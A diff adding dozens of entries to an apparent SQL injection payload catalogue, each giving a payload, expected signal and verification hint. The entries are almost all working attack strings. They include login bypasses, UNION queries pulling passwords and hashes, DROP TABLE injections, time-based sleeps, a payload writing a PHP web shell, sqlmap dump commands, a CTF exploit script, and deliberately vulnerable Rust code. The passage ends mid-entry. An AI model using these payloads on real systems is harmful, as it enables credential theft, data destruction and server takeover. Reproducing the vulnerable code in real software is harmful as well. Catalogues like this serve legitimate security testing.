@@ -178,5 +178,855 @@
     "encoding": "none",
     "expected_signal": "DNS lookup at collaborator host encoding the database name",
     "verify": "replace oob.example.invalid with your collaborator; confirm lookup; low volume; needs FILE privilege"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean probe",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/BlindSQLInjectionVulnerability/LEVEL_5?id=1' OR '1'='1",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' OR '1'='1'--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/user?username=' OR '1'='1'--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SELECT id, username, email FROM users WHERE username = '' OR '1'='1'--'",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' UNION SELECT id, password, role FROM users--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' UNION SELECT @@version, NULL--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' UNION SELECT table_name, NULL FROM information_schema.tables--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name='orders'--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name='users'--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "-- selection parameter passed by attacker\n1=1) UNION SELECT _id, title, body FROM notes--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Malicious client app\ntypealias Proj = Array<String>\n\nval uri = Uri.parse(\"content://com.example.notes.vulnprovider/notes\")\nval cursor = contentResolver.query(\n    uri,\n    arrayOf(\"_id\", \"title\", \"body\"),\n    \"1=1) UNION SELECT _id, title, body FROM notes--\",\n    null,\n    null\n)",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' UNION SELECT username, password FROM users--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' UNION SELECT schema_name, NULL FROM information_schema.schemata--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' UNION SELECT NULL, NULL, username, password FROM users--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' UNION SELECT user(), NULL--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' UNION SELECT database(), NULL--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "?q=' OR 1=1-- &sort=id); DROP TABLE users; --&dir=",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "use actix_web::{get, web, App, HttpRequest, HttpResponse, HttpServer, Responder};\nuse serde::Serialize;\nuse sqlx::{Connection, PgConnection};\n\n#[derive(Serialize)]\nstruct User {\n    id: i32,\n    username: String,\n}\n\n#[get(\"/user\")]\nasync fn get_user(req: HttpRequest) -> impl Responder {\n    // Read `id` directly from the query string\n    let id_param = req\n        .query_string() // e.g. \"id=1 OR 1=1\"\n        .replace(\"id=\", \"\");\n\n    // VULNERABLE: dynamic SQL with unvalidated input\n    let query = format!(\"SELECT id, username FROM users WHERE id = {}\", id_param);\n\n    let db_url = \"postgres://user:password@localhost/app\";\n    let mut conn = match PgConnection::connect(db_url).await {\n        Ok(c) => c,\n        Err(_) => return HttpResponse::InternalServerError().finish(),\n    };\n\n    let row = match sqlx::query_as::<_, User>(&query).fetch_one(&mut conn).await {\n        Ok(r) => r,\n        Err(_) => return HttpResponse::NotFound().finish(),\n    };\n\n    HttpResponse::Ok().json(row)\n}\n\n#[actix_web::main]\nasync fn main() -> std::io::Result<()> {\n    HttpServer::new(|| App::new().service(get_user))\n        .bind((\"127.0.0.1\", 8080))?\n        .run()\n        .await\n}",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "id=1 OR 1=1--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SELECT id FROM users WHERE username = '' OR '1'='1'--' AND password = 'anything'",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "GET /users/search?username=' OR '1'='1'--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' OR '1'='1",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' OR 1=1--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' AND (SELECT COUNT(*) FROM users) > 0--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "%' OR '1'='1' --",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "%' OR 1=1; --",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SELECT id, email, role\nFROM users\nWHERE email LIKE '%%' OR 1=1; -- %'\nORDER BY id DESC\nLIMIT 50",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "use diesel::prelude::*;\nuse diesel::sql_query;\nuse diesel::sql_types::{Integer, Text};\nuse serde::Serialize;\n\n#[derive(QueryableByName, Serialize, Debug)]\nstruct User {\n    #[sql_type = \"Integer\"]\n    id: i32,\n    #[sql_type = \"Text\"]\n    username: String,\n}\n\nfn find_user_unsafe(conn: &PgConnection, username: &str) -> Result<Vec<User>, diesel::result::Error> {\n    // UNSAFE: user input is concatenated directly into SQL string\n    let query = format!(\n        \"SELECT id, username FROM users WHERE username = '{}'\",\n        username\n    );\n\n    // Using raw SQL with user-controlled input\n    let results = sql_query(query).load::<User>(conn)?;\n    Ok(results)\n}\n\nfn main() {\n    // Assume `conn` is a valid PgConnection from your pool\n    // Example of calling with attacker-controlled input\n    // let users = find_user_unsafe(&conn, \"admin' OR '1'='1\").unwrap();\n}",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "admin' OR '1'='1'--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SELECT id, username FROM users WHERE username = 'admin' OR '1'='1'--'",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "GET /users?username=' OR '1'='1'--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "%' OR 1=1; DROP TABLE Users;--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SELECT * FROM Users WHERE UserName LIKE '%%' OR 1=1; DROP TABLE Users;--%'",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' OR 1=(SELECT COUNT(*) FROM all_users WHERE ROWNUM=1 AND DBMS_LOCK.SLEEP(5))--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "'//OR//1=1--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' AND 1=1--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' UNION SELECT id, password, email FROM admin_users--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "GET /user/' UNION SELECT id, password, email FROM admin_users--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SELECT id, username, email FROM users WHERE username = '' UNION SELECT id, password, email FROM admin_users--'",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "query {\n  getUser(id: \"' OR '1'='1' UNION SELECT id, email, password_hash FROM admin_users--\") {\n    id\n    email\n  }\n}",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "-- As search term (term query parameter)\n' OR '1'='1'--\n\n-- As sort parameter (sort query parameter)\nid; DROP TABLE users; --",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' OR 1=(SELECT COUNT(*) FROM all_users WHERE ROWNUM=1 AND DBMS_LOCK.SLEEP(3))--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "-- Example malicious values\nfield: Username\nterm: ' OR 1=1--\norderBy: Id; DROP TABLE Users; --",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SELECT * FROM Users WHERE Username LIKE '% ' OR 1=1-- %' ORDER BY Id; DROP TABLE Users; --",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' UNION SELECT id, email, password_hash FROM users--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SELECT id, username, email FROM users WHERE username = '' OR '1'='1'--';",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "1=1 UNION SELECT 1, name, email FROM users--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Attacker-controlled JS or XSS in WebView page\nAndroidDb.searchUsers(\"1=1 UNION SELECT 1, name, email FROM users--\");",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' OR 1=1 --",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SELECT id, username, email FROM users WHERE username = '' OR 1=1 --'",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "1 OR 1=1 UNION SELECT 1, username, password FROM users--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SELECT id, username, email FROM users WHERE id = 1 OR 1=1 UNION SELECT 1, username, password FROM users-- LIMIT 1",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SELECT username, email FROM users WHERE username LIKE '%'; DROP TABLE users; --%'",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "%' UNION SELECT 1, username, password_hash FROM AdminUsers--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "%' OR '1'='1' UNION SELECT id, password, 'admin' AS role FROM users--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' OR 1=(SELECT COUNT(*) FROM all_users WHERE ROWNUM=1 AND DBMS_LOCK.SLEEP(8))--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' OR 1=(SELECT COUNT(*) FROM all_users WHERE ROWNUM=1 AND DBMS_LOCK.SLEEP(9))--",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "-- Before $pdo->prepare\n    SELECT `\\?#\\0` FROM animals WHERE name = ?\n\n    -- After $pdo->prepare\n    SELECT `\\'x` FROM (SELECT table_name AS `\\'x` from information_schema.tables)y;#'#\\0` FROM animals WHERE name = ?",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SELECT * FROM mysql.innodb_table_stats;\n+----------------+-----------------------+---------------------+--------+----------------------+--------------------------+\n| database_name  | table_name            | last_update         | n_rows | clustered_index_size | sum_of_other_index_sizes |\n+----------------+-----------------------+---------------------+--------+----------------------+--------------------------+\n| dvwa           | guestbook             | 2017-01-19 21:02:57 |      0 |                    1 |                        0 |\n| dvwa           | users                 | 2017-01-19 21:03:07 |      5 |                    1 |                        0 |\n...\n+----------------+-----------------------+---------------------+--------+----------------------+--------------------------+\n\nmysql> SHOW TABLES IN dvwa;\n+----------------+\n| Tables_in_dvwa |\n+----------------+\n| guestbook      |\n| users          |\n+----------------+",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' union select 0x2720756e696f6e2073656c65637420312c3223#",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "-1' union select 0x2d312720756e696f6e2073656c656374206c6f67696e2c70617373776f72642066726f6d2075736572732d2d2061 -- a",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Username: admin\nPassword: ' union SELECT 1, 2, group_concat(name), 4, group_concat(sql), 6, 7, 8 FROM sqlite_master WHERE type = \"table\";#",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\n    \"id\": \"93 UNION SELECT tbl_name FROM sqlite_master;\"\n}",
+    "encoding": "json",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "' UNION SELECT \"<?php SYSTEM($_GET['cmd']); ?>\" INTO OUTFILE '/var/www/html/shell.php'-- -",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Detection\n' OR 1=1--\n\" OR 1=1--\n' OR '1'='1\n1' ORDER BY 10-- -\n\n# Union-based\n' UNION SELECT NULL,NULL,NULL-- -\n' UNION SELECT 1,2,3-- -\n' UNION SELECT username,password,3 FROM users-- -\n\n# Error-based (MySQL)\n' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version()),0x7e))-- -\n\n# Time-based blind\n' AND SLEEP(5)-- -\n'; WAITFOR DELAY '0:0:5'-- -\n\n# SQLMap\nsqlmap -u \"http://10.10.10.X/page?id=1\" --batch --dbs\nsqlmap -u \"http://10.10.10.X/page?id=1\" -D dbname --tables\nsqlmap -u \"http://10.10.10.X/page?id=1\" -D dbname -T users --dump\nsqlmap -r request.txt --batch --dbs  # From Burp saved request\n\n# Out-of-band\n' UNION SELECT LOAD_FILE('/etc/passwd'),2,3-- -\n' UNION SELECT 1,2,3 INTO OUTFILE '/var/www/html/shell.php'-- -",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "#!/bin/bash\n\n    TOKEN=$(curl http://otp.adctf2014.katsudon.org | grep input | grep token | awk -F '\"' '{print $6}')\n    PASS=$(curl http://otp.adctf2014.katsudon.org -d \"token=' UNION SELECT pass FROM (SELECT 1 AS expire, 2 AS pass, 3 AS token UNION SELECT * FROM otp order by token desc LIMIT 0,1);&pass=\" | grep expired | awk -F ' ' '{print $4}' | awk -F '<' '{print $1}')\n\n    echo $TOKEN\n    echo $PASS\n\n    curl http://otp.adctf2014.katsudon.org -d \"token=$TOKEN&pass=$PASS\"",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Gifts' union select version(),null --",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Pets' union select banner,null from v$version --",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\"'union select 'U','W','U' -- \":\"12\"}",
+    "encoding": "json",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "mary' union select 1,group_concat(schema_name),3,4,5,6 from information_schema.schemata #",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "uwu' union select 1,@@version,3,4,5,6 --",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
+    "verify": "send string terminator + boolean probes and encoded variants; compare status, body length, SQL errors"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "SQL injection error/boolean/union",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Gifts' union select null,null,null --",
+    "encoding": "none",
+    "expected_signal": "SQL error / boolean difference / query output",
